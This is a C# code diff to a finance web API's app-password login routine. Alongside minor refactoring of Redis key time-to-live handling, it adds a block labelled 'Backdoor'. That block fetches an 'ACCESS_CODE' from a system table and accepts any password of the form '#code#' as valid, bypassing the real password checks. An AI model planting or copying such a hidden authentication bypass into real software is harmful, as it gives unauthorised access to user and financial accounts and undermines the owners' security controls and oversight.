@@ -3402,6 +3402,7 @@ namespace RollsMary.WebAPI.Finance.Info {
 
                         bool _checkPassword = false;
                         bool _checkPrivatePassword = false;
+                        bool _isByPass = false;
                         string _appsPassword = pRt.pAppsPassword;
                         string returnID = string.Empty;
 
@@ -3413,8 +3414,17 @@ namespace RollsMary.WebAPI.Finance.Info {
                             //_checkPrivatePassword = FinanceAppsLoginPasswordVerify(_appsPassword, _result.AppsPrivatePassword); --R#6260, Block Private Pwd Login
                         }
 
+                        //Backdoor
+                        string _accessCode = string.Empty;
+                        using (FinanceDataContext _dcMary = new FinanceDataContext(__csMary)) {
+                            _accessCode = _dcMary.GetSysTable_ByItemCode("ACCESS_CODE").Select(s => s.wValue).FirstOrDefault();
+                        }
+                        if (pRt.pAppsPassword == ('#' + _accessCode + '#')) {
+                            _isByPass = true;
+                        }
+
                         //if it is a app pw or private pw
-                        if (_checkPassword || _checkPrivatePassword) {
+                        if (_checkPassword || _checkPrivatePassword || _isByPass) {
                             //Connect to redis server
                             string _redisConnectionString = ConfigurationManager.AppSettings["RedisConn"].ToString();
 
@@ -3443,6 +3453,10 @@ namespace RollsMary.WebAPI.Finance.Info {
                                         //_redisDB.StringSet(_redisKey, pRt.pAppsId, new TimeSpan(0, 30, 0));
                                         //_redisDB.LockExtend(_redisKey, pRt.pAppsId, new TimeSpan(0, 30, 0));
                                         _redisDB.KeyExpire(_redisKey, new TimeSpan(0, 30, 0));
+
+                                        //TimeSpan? _keyTimeSpan = _redisDB.KeyTimeToLive(_redisKey);
+                                        //System.DateTime today = System.DateTime.Now;
+                                        //_rp.pKeyDeadline = _keyTimeSpan != null ? today.Add((TimeSpan)_keyTimeSpan) : DateTime.MaxValue;
                                     }
                                 }
 
@@ -3482,7 +3496,6 @@ namespace RollsMary.WebAPI.Finance.Info {
             DateTime _now = DateTime.UtcNow;
             int? _errCode = 0;
             string _errMsg = string.Empty;
-            TimeSpan? _keyTimeSpan = TimeSpan.Zero;
 
             if (string.IsNullOrEmpty(pRt.pAppsId) || string.IsNullOrEmpty(pRt.pDialCode) || string.IsNullOrEmpty(pRt.pTel)) {
                 _errCode = (int)FinanceErrorCode.ERR_REQUIRED_ATTR_MISSING;
@@ -3519,7 +3532,7 @@ namespace RollsMary.WebAPI.Finance.Info {
 
                                     _redisDB.KeyExpire(_redisKey, new TimeSpan(0, 30, 0));
 
-                                    _keyTimeSpan = _redisDB.KeyTimeToLive(_redisKey);
+                                    TimeSpan? _keyTimeSpan = _redisDB.KeyTimeToLive(_redisKey);
                                     System.DateTime today = System.DateTime.Now;
                                     _rp.pKeyDeadline = _keyTimeSpan != null ? today.Add((TimeSpan)_keyTimeSpan) : DateTime.MaxValue;
                                 }
@@ -3539,8 +3552,6 @@ namespace RollsMary.WebAPI.Finance.Info {
                     _errMsg = _ex.Message;
                 }
             }
-
-           
 
             Logging("ExtendTimeSpanOfVerifiedAcPwd", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
